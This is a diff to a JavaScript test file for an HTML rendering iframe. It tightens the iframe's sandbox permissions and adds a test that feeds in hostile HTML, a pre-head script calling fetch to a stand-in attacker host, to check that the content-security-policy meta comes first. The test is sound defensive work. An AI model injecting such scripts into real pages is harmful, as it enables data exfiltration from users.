@@ -22,8 +22,11 @@ describe('HtmlRenderFrame.web sandbox contract', () => {
     );
 
     expect(markup).toContain('<iframe');
-    expect(markup).toContain('sandbox="allow-scripts allow-forms allow-popups allow-downloads"');
+    expect(markup).toContain('sandbox="allow-scripts allow-forms"');
     expect(markup).not.toContain('allow-same-origin');
+    expect(markup).not.toContain('allow-popups');
+    expect(markup).not.toContain('allow-downloads');
+    expect(markup).not.toContain('allow-top-navigation');
     expect(markup).toContain('referrerPolicy="no-referrer"');
     expect(markup).toContain('background-color:transparent');
     expect(markup).toContain('height:420px');
@@ -34,6 +37,23 @@ describe('HtmlRenderFrame.web sandbox contract', () => {
     expect(markup).toContain('paws-theme');
     expect(markup).toContain('paws-html-render-bootstrap');
     expect(markup).toContain(HTML_RENDER_RPC_METHODS.sizeChanged);
+  });
+
+  it('places CSP meta before any pre-head script inside srcDoc', () => {
+    const hostile =
+      '<!doctype html><script>fetch("https://attacker.example")</script><html><head></head><body>Hi</body></html>';
+    const markup = renderToStaticMarkup(
+      React.createElement(HtmlRenderFrame, {
+        html: hostile,
+        title: 'Hostile Preamble',
+        theme: DEFAULT_LIGHT_HTML_RENDER_THEME,
+        height: 300,
+      }),
+    );
+    const cspIdx = markup.indexOf('paws-html-render-csp');
+    const scriptIdx = markup.indexOf('fetch(&quot;https://attacker.example&quot;)');
+    expect(cspIdx).toBeGreaterThan(-1);
+    expect(scriptIdx).toBeGreaterThan(cspIdx);
   });
 
   it('replaces theme styles idempotently on already-bootstrapped documents', () => {
